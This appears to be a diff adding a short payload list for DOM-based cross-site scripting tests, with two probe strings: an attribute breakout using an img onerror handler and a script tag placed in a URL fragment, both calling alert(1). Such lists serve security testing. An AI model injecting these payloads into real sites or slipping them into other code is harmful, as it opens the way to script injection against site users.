@@ -1,0 +1,3 @@
+# DOM-based XSS payloads — client-side sink contexts
+"><img src=x onerror=alert(1)>
+#<script>alert(1)</script>
